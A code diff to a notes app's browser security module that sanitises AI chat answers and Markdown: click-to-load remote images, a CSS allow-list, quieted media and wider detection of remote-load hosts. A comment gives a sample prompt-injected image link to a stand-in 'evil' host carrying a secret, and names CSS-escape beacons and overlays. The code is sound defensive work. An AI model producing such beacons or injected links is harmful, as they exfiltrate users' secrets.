@@ -10,8 +10,11 @@
  *  2. TrellisSafe.sha256Hex(text): Web Crypto SHA-256, the identity of shared plug-in code (js/wave5-big.js).
  *  3. TrellisSafe.aiHTML(html): AI answers (chat, AI search overview) never load a remote image by themselves: each one
  *     becomes a "load image from <host>" button (prompt-injected ![](https://evil/?d=secret) can't exfiltrate with zero
- *     clicks); links open with rel="noopener noreferrer" and show their domain. TrellisSafe.remoteImages(md) lists the hosts
- *     of remote images in Markdown (the AI writer warns before the text is inserted).
+ *     clicks); links open with rel="noopener noreferrer" and show their domain; no author CSS survives (round 2, SUP-R2-01:
+ *     CSS escapes such as "\75rl(" defeated a url() regex). TrellisSafe.remoteImages(md) lists the hosts any remote-load
+ *     vector in Markdown / HTML would contact (images, media, frames, CSS, srcset …; the AI writer warns before inserting).
+ *     TrellisSafe.css / cleanStyles / quietMedia: the CSS allow-list and the media rules the notes renderer uses
+ *     (WEB-R2-01 / SUP-R2-02: js/parity.js notesMarkdownHTML, js/wave11-sec.js scrubHTML and its DOM safety net).
  *  4. TrellisVault: secrets the browser builds used to keep in plain localStorage (self-hosted sync token, WebDAV password,
  *     Google refresh token and OAuth client secret, capture token, remembered sync-encryption keys, Trello / Microsoft /
  *     Dropbox tokens, issue-source tokens) are AES-GCM encrypted with a non-extractable key kept in IndexedDB (the scheme
@@ -97,11 +100,102 @@
      ====================================================================== */
   const hostOf = u => { try { const x = new URL(u, "https://invalid.invalid/"); return x.host === "invalid.invalid" ? "" : x.host; } catch (e) { return ""; } };
   const localImg = s => /^blob:/i.test(s) || /^data:image\/(png|jpe?g|gif|webp|bmp|avif);/i.test(s);
-  /** Markdown → the hosts of remote images it would load (deduplicated). */
+  const localMedia = s => /^(blob:|attachment:|data:(audio|video|image)\/)/i.test(String(s || "").trim());
+
+  /* Inline CSS (SUP-R2-01 / WEB-R2-01). A text regex can't see through CSS escapes ("\75rl(" is url(, "image\2dset(" is
+     image-set( …), so a declaration is kept only when its property is on a short layout / colour list and its value uses
+     plain characters: no backslash, quotes, comments, "@", or functions other than calc() and colour functions. No value
+     can then load anything, and z-index, inset or a position other than relative (overlays) never pass. Used for the
+     app's own markup (KaTeX, image widths, table alignment); author CSS in notes and AI answers is removed outright. */
+  const CSS_PROP = /^(?:(?:min-|max-)?(?:width|height)|vertical-align|text-align|text-indent|(?:margin|padding)(?:-(?:top|right|bottom|left))?|top|right|bottom|left|border(?:-(?:top|right|bottom|left))?(?:-(?:width|style|color))?|color|background-color|font-(?:size|weight|style)|line-height|letter-spacing|text-decoration|white-space)$/;
+  const CSS_VAL = /^[#%.,+\-\w\s()/]{1,160}$/;
+  /** A style attribute value → the declarations that are safe to keep ("" when none). */
+  function safeCss(style) {
+    const out = [];
+    String(style == null ? "" : style).split(";").forEach(d => {
+      const i = d.indexOf(":"); if (i < 0) return;
+      const prop = d.slice(0, i).trim().toLowerCase(), val = d.slice(i + 1).trim();
+      if (!(CSS_PROP.test(prop) || (prop === "position" && /^(relative|static)$/i.test(val))) || !CSS_VAL.test(val)) return;
+      if ((val.match(/[\w-]*\(/g) || []).some(f => !/^(calc|rgba?|hsla?)\($/i.test(f))) return;
+      out.push(prop + ":" + val);
+    });
+    return out.join(";");
+  }
+  const under = (root, sel) => (root.matches && root.matches(sel) ? [root] : []).concat([...root.querySelectorAll(sel)]);
+  /** Remove <style> elements under root and pass every style attribute through safeCss (dropped when nothing is left). */
+  function cleanStyles(root) {
+    let n = 0;
+    under(root, "style").forEach(el => { el.remove(); n++; });
+    under(root, "[style]").forEach(el => {
+      const v = el.getAttribute("style"); const c = safeCss(v); if (c === v) return;
+      n++; if (c) el.setAttribute("style", c); else el.removeAttribute("style");
+    });
+    return n;
+  }
+  /**
+   * Remote loads in rendered Markdown other than images (WEB-R2-01 / SUP-R2-02). Audio and video stay players that fetch
+   * nothing until the user presses play (preload="none", controls, no autoplay, no outside poster, outside <track> removed).
+   * srcset, background, ping, lowsrc and dynsrc attributes, <input type="image">, <picture> sources and SVG <image> / <use> /
+   * <feImage> pointing outside the document are removed. Images keep the designed handling (shown, no referrer:
+   * js/redteam-client.js). → the number of changes.
+   */
+  function quietMedia(root) {
+    let n = 0;
+    under(root, "audio, video").forEach(m => {
+      const own = m.getAttribute("src"); const srcs = [...m.querySelectorAll("source")].map(s => s.getAttribute("src") || "");
+      const local = own ? localMedia(own) : srcs.length > 0 && srcs.every(localMedia);
+      if (m.hasAttribute("autoplay")) { m.removeAttribute("autoplay"); n++; }
+      if (m.hasAttribute("poster") && !localMedia(m.getAttribute("poster"))) { m.removeAttribute("poster"); n++; }
+      m.querySelectorAll("track").forEach(t => { if (!localMedia(t.getAttribute("src") || "")) { t.remove(); n++; } });
+      if (!local && m.getAttribute("preload") !== "none") { m.setAttribute("preload", "none"); m.setAttribute("controls", ""); n++; }
+    });
+    under(root, "picture source, input[type=image i], image, use, feImage").forEach(el => {
+      const tag = el.localName.toLowerCase();
+      if (tag === "use" || tag === "image" || tag === "feimage") { const h = el.getAttribute("href") || el.getAttribute("xlink:href") || ""; if (!h || h.startsWith("#") || (tag !== "use" && localImg(h))) return; }
+      el.remove(); n++;
+    });
+    under(root, "[srcset], [background], [ping], [lowsrc], [dynsrc]").forEach(el => {
+      ["srcset", "background", "ping", "lowsrc", "dynsrc"].forEach(a => { if (el.hasAttribute(a)) { el.removeAttribute(a); n++; } });
+    });
+    return n;
+  }
+  const cssUnescape = s => String(s).replace(/\\([0-9a-f]{1,6})\s?/gi, (m, h) => { const c = parseInt(h, 16); return c > 0 && c <= 0x10ffff ? String.fromCodePoint(c) : ""; }).replace(/\\(.)/g, "$1");
+  const unq = v => String(v || "").trim().replace(/^(["'])([\s\S]*)\1$/, "$2");
+  /**
+   * Markdown or HTML → the hosts it would load something from whenever it is displayed (deduplicated; "?" for CSS that
+   * loads from an address this can't read): images, media, frames, objects, style sheets, backgrounds, srcset, CSS url() /
+   * image-set() / @import (CSS escapes decoded first) and the editor's PDF / video / audio blocks. The AI writer warns with
+   * this before its text goes into a note (SUP-02, SUP-R2-01).
+   */
   function remoteImages(md) {
     const out = new Set(); const s = String(md || "");
-    s.replace(/!\[[^\]]*\]\(\s*<?([^)\s>]+)/g, (m, u) => { if (!localImg(u)) { const h = hostOf(u); if (h) out.add(h); } return m; });
-    s.replace(/<img\b[^>]*\bsrc\s*=\s*["']?([^"'\s>]+)/gi, (m, u) => { if (!localImg(u)) { const h = hostOf(u); if (h) out.add(h); } return m; });
+    const add = u => {
+      u = unq(u).replace(/&amp;/g, "&");
+      if (!u || localImg(u) || localMedia(u) || u.startsWith("#")) return false;
+      if (u.startsWith("//")) u = "https:" + u;
+      if (!/^[a-z][a-z0-9+.-]*:/i.test(u)) return false;
+      const h = hostOf(u); if (h) out.add(h); return !!h;
+    };
+    s.replace(/!\[[^\]]*\]\(\s*<?([^)\s>]+)/g, (m, u) => { add(u); return m; });
+    s.replace(/\[[^\]]*\]\(\s*<?([^)\s>]+)>?\s+"(?:pdf|video|audio)"\s*\)/gi, (m, u) => { add(u); return m; });
+    s.replace(/<[a-z][^>]*>/gi, tag => {
+      const link = /^<a\b/i.test(tag);
+      tag.replace(/\s(?:src|data|poster|background|lowsrc|dynsrc|href|xlink:href)\s*=\s*("[^"]*"|'[^']*'|[^\s>]+)/gi, (m, u) => { if (!link) add(u); return m; });
+      tag.replace(/\ssrcset\s*=\s*("[^"]*"|'[^']*'|[^\s>]+)/gi, (m, v) => { unq(v).split(",").forEach(c => add(c.trim().split(/\s+/)[0])); return m; });
+      if (/^<meta\b/i.test(tag)) tag.replace(/\scontent\s*=\s*("[^"]*"|'[^']*'|[^\s>]+)/gi, (m, v) => { const u = /url\s*=\s*(\S+)/i.exec(unq(v)); if (u) add(u[1]); return m; });
+      return tag;
+    });
+    const css = [];
+    s.replace(/\sstyle\s*=\s*("[^"]*"|'[^']*'|[^\s>]+)/gi, (m, v) => { css.push(unq(v)); return m; });
+    s.replace(/<style\b[^>]*>([\s\S]*?)(?:<\/style>|$)/gi, (m, v) => { css.push(v); return m; });
+    css.forEach(c => {
+      const d = cssUnescape(c.replace(/&quot;|&#0*34;/gi, '"').replace(/&#0*39;|&apos;/gi, "'").replace(/&amp;/g, "&"));
+      d.replace(/(?:url|image-set|image|cross-fade|src)\(\s*(["']?)([^"')\s]*)|@import\s*(["'])([^"']*)/gi, (m, q, u, q2, u2) => {
+        const v = u || u2 || "";
+        if (!add(v) && !localImg(v) && !localMedia(v) && !v.startsWith("#")) out.add("?");
+        return m;
+      });
+    });
     return [...out];
   }
   /** Sanitised HTML of an AI answer → the same with remote images held back and links labelled. */
@@ -122,7 +216,12 @@
       }
       el.remove();
     });
-    root.querySelectorAll("[style]").forEach(el => { if (/url\s*\(|image-set|@import|expression/i.test(el.getAttribute("style"))) el.removeAttribute("style"); });
+    // SUP-R2-01: no author CSS in an AI answer at all (an escaped "\75rl(" beacon, a position:fixed overlay over the app).
+    // The one exception is the markup KaTeX writes for a formula, and only declarations that pass safeCss.
+    root.querySelectorAll("[style]").forEach(el => {
+      const c = el.closest(".katex-html") ? safeCss(el.getAttribute("style")) : "";
+      if (c) el.setAttribute("style", c); else el.removeAttribute("style");
+    });
     root.querySelectorAll("[srcset], [background], [ping]").forEach(el => { el.removeAttribute("srcset"); el.removeAttribute("background"); el.removeAttribute("ping"); });
     root.querySelectorAll("a[href]").forEach(a => {
       if (a.dataset.act) return; // the app's own in-page links (citations, [[task:…]])
@@ -138,7 +237,7 @@
     return tpl.innerHTML;
   }
 
-  W.TrellisSafe = { url: safeUrl, color: safeColor, scriptUrl, cleanData, sha256Hex, aiHTML, remoteImages, hostOf, t: IT };
+  W.TrellisSafe = { url: safeUrl, color: safeColor, scriptUrl, cleanData, sha256Hex, aiHTML, remoteImages, remoteHosts: remoteImages, hostOf, css: safeCss, cleanStyles, quietMedia, t: IT };
   if (typeof W.safeUrl !== "function") W.safeUrl = safeUrl;
   if (typeof W.safeColor !== "function") W.safeColor = safeColor;
 
